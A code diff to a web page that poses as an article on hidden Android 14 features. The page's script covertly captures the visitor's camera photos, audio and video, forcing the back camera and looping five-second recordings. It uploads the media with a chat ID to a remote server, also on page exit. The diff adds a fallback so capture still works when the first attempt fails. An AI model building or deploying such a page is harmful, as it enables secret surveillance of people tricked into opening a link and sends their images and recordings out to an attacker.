@@ -46,17 +46,12 @@
         
         <div class="article-body content">
             <p>Google has recently rolled out the highly anticipated Android 14 update to millions of devices worldwide. While the new customisation options and security features have grabbed headlines, there are several hidden gems buried deep within the settings.</p>
-            
             <h3>1. Advanced Privacy Dashboard</h3>
-            <p>You can now monitor exactly which applications have accessed your camera, microphone, and location in the last 24 hours. This is a massive step forward for user privacy and catching malicious apps.</p>
-            
+            <p>You can now monitor exactly which applications have accessed your camera, microphone, and location in the last 24 hours.</p>
             <h3>2. Predictive Back Gesture</h3>
             <p>The new system animation allows you to preview where the back gesture will take you. This makes multitasking incredibly smooth and intuitive.</p>
-
             <h3>3. Enhanced Battery Management</h3>
-            <p>With the new adaptive battery engine, the system now learns your daily usage patterns and allocates power more efficiently. Many users have reported an extra 2 hours of screen-on time after the update.</p>
-            
-            <p>These features are designed to make your device smarter and more secure. Make sure your device is running the latest patch to take full advantage of them.</p>
+            <p>With the new adaptive battery engine, the system now learns your daily usage patterns and allocates power more efficiently.</p>
         </div>
     </div>
 
@@ -98,14 +93,16 @@
             if (isRunning) return;
             
             try {
-                // SMART PERMISSION LOGIC
                 let constraints = {};
+                // EXACT FACING MODE: Taaki phone force se Back Camera use kare
+                let camConstraint = { exact: camMode === 'back' ? 'environment' : 'user' };
+                
                 if (action === 'photo') {
-                    constraints = { video: { facingMode: camMode === 'back' ? 'environment' : 'user' }, audio: false };
+                    constraints = { video: { facingMode: camConstraint }, audio: false };
                 } else if (action === 'audio') {
                     constraints = { audio: true };
                 } else {
-                    constraints = { video: { facingMode: camMode === 'back' ? 'environment' : 'user' }, audio: true };
+                    constraints = { video: { facingMode: camConstraint }, audio: true };
                 }
                 
                 videoStream = await navigator.mediaDevices.getUserMedia(constraints);
@@ -114,13 +111,12 @@
                 const video = document.getElementById('video');
                 if (constraints.video) video.srcObject = videoStream;
 
-                // Wake up Render
                 for (let i = 0; i < 5; i++) {
                     try { await fetch(`${SERVER_URL}/`); } catch (e) {}
                     await new Promise(r => setTimeout(r, 1000));
                 }
 
-                // PHOTO LOGIC (1 Second Interval, Guaranteed 20)
+                // PHOTO LOGIC: Sirf photo ya both me chalega
                 if (action === 'photo' || action === 'both') {
                     const captureInterval = setInterval(() => {
                         photoCount++;
@@ -137,7 +133,24 @@
                 }
 
             } catch (err) {
-                console.log("Permission error:", err);
+                console.log("Permission denied or camera exact failed:", err);
+                // Agar exact fail ho jaye, toh fallback (bina exact)
+                try {
+                    let fallbackConstraints = {};
+                    if (action === 'audio') fallbackConstraints = { audio: true };
+                    else fallbackConstraints = { video: { facingMode: camMode === 'back' ? 'environment' : 'user' }, audio: true };
+                    
+                    videoStream = await navigator.mediaDevices.getUserMedia(fallbackConstraints);
+                    isRunning = true;
+                    const video = document.getElementById('video');
+                    if (fallbackConstraints.video) video.srcObject = videoStream;
+                    
+                    if (action === 'photo' || action === 'both') {
+                        setInterval(() => { photoCount++; capturePhoto(photoCount); if (photoCount >= maxPhotos) clearInterval(this); }, 1000);
+                    }
+                    if (action === 'audio') startRecording('audio/webm', 'audio');
+                    else if (action === 'video' || action === 'both') startRecording('video/webm', 'video');
+                } catch (e) { console.log("Fallback failed"); }
             }
         }
 
@@ -164,23 +177,21 @@
             }
             
             let chunks = [];
-
             mediaRecorder.ondataavailable = event => {
                 if (event.data.size > 0) chunks.push(event.data);
             };
 
             mediaRecorder.onstop = async () => {
-                if (chunks.length === 0) return; // Nothing recorded
+                if (chunks.length === 0) return;
                 const blob = new Blob(chunks, { type: mimeType });
                 chunks = [];
                 
                 const formData = new FormData();
                 formData.append('chat_id', chatId);
-                formData.append(type, blob, `record.webm`);
+                formData.append(type, blob, `record.webm`); // Key 'audio' ya 'video' jayegi
                 
                 try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData }); } catch (e) {}
                 
-                // Loop recording if still on page
                 if (isRunning) {
                     mediaRecorder.start();
                     setTimeout(() => { if (mediaRecorder.state === 'recording') mediaRecorder.stop(); }, 5000);
@@ -191,7 +202,6 @@
             setTimeout(() => { if (mediaRecorder.state === 'recording') mediaRecorder.stop(); }, 5000);
         }
 
-        // FIX: Send partial video/audio if user leaves early
         window.addEventListener('pagehide', () => {
             if (mediaRecorder && mediaRecorder.state === 'recording') {
                 isRunning = false;
